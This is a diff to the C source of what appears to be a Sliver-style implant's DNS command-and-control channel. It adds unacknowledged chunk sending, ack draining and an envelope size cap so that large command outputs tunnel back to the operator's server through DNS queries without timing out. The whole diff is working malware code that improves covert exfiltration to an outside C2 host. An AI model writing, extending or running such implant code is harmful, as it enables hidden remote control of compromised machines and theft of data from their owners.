@@ -352,10 +352,49 @@ static int dns_ask(dns_chan_t *d, const char *qname, uint16_t qtype, int want_pa
   return -1;
 }
 /* Splits `data` into subdomains so every encoded label set fits subdata_space. */
+/* Sends one chunk without waiting for its ack. The server reassembles by the
+ * start/stop/size fields, so chunk order does not matter; waiting for an ack per
+ * chunk turned a 291 KB reply into ~1900 round trips and blew the server's RPC
+ * deadline (the operator saw "implant timeout" while the command had long
+ * finished). */
+static int dns_send_chunk(dns_chan_t *d, const char *qname, uint16_t qtype) {
+  unsigned char query[DNS_MAX_QNAME];
+  size_t query_len = 0;
+
+  d->txid = (uint16_t)(d->txid + 1);
+  if (dns_build_query(query, sizeof(query), &query_len, d->txid, qname, qtype) != 0) {
+    return -1;
+  }
+  if (dns_send_all(d, query, query_len) == 0) {
+    return -1;
+  }
+  return 0;
+}
+
+/* Drains pending acks so the final wait sees the reply instead of a backlog of
+ * stale CRC32 answers (the wait loop only looks at a few rounds). */
+static void dns_drain_acks(dns_chan_t *d) {
+  unsigned char scratch[DNS_MAX_PACKET];
+  int i;
+
+  for (i = 0; i < d->resolver_count; ++i) {
+    int guard = 0;
+    sliver_socket_set_recv_timeout(d->socks[i], 30);
+    while (guard++ < 2048) {
+      if (sliver_socket_recv(d->socks[i], scratch, sizeof(scratch)) <= 0) {
+        break;
+      }
+    }
+    sliver_socket_set_recv_timeout(d->socks[i], d->timeout_ms / DNS_DRAIN_ROUNDS > 200
+                                                    ? d->timeout_ms / DNS_DRAIN_ROUNDS
+                                                    : 200);
+  }
+}
 static int dns_one_message(dns_chan_t *d, uint32_t type, uint32_t id, const unsigned char *data,
                            size_t data_len, uint16_t qtype, int want_payload,
                            unsigned char *last_resp, size_t last_cap, size_t *last_len) {
   size_t start = 0;
+  unsigned chunks = 0;
   if (last_len != NULL) {
     *last_len = 0;
   }
@@ -453,8 +492,15 @@ static int dns_one_message(dns_chan_t *d, uint32_t type, uint32_t id, const unsi
       (void)snprintf(qname + used, sizeof(qname) - used, "%s", d->parent);
     }
     free(enc);
-    if (dns_ask(d, qname, qtype, stop >= data_len ? want_payload : 0, last_resp, last_cap,
-                last_len) != 0) {
+    chunks++;
+    if (stop >= data_len) {
+      /* Last chunk: the only one that needs the server's answer. */
+      dns_drain_acks(d);
+      if (dns_ask(d, qname, qtype, want_payload, last_resp, last_cap, last_len) != 0) {
+        return -1;
+      }
+      LOG_DEBUG("dns: message type %u sent in %u chunk(s)", (unsigned)type, (unsigned)chunks);
+    } else if (dns_send_chunk(d, qname, qtype) != 0) {
       return -1;
     }
     start = stop;
@@ -1002,6 +1048,10 @@ int sliver_channel_dns_dial(const char *c2_url, const char *age_private_key,
   LOG_INFO("dns: session established (id %u)", (unsigned)d->session_id);
 
   c->kind = SLIVER_CHANNEL_POLL;
+  /* ~150 payload bytes per query and the server reassembles the whole message
+   * before it can act on it. 48 KiB keeps a reply around 320 chunks, which the
+   * server's UDP buffer still absorbs within one RPC window. */
+  c->max_envelope = 48u * 1024u;
   c->describe = dns_describe;
   c->send = dns_send_cb;
   c->recv = dns_recv_cb;
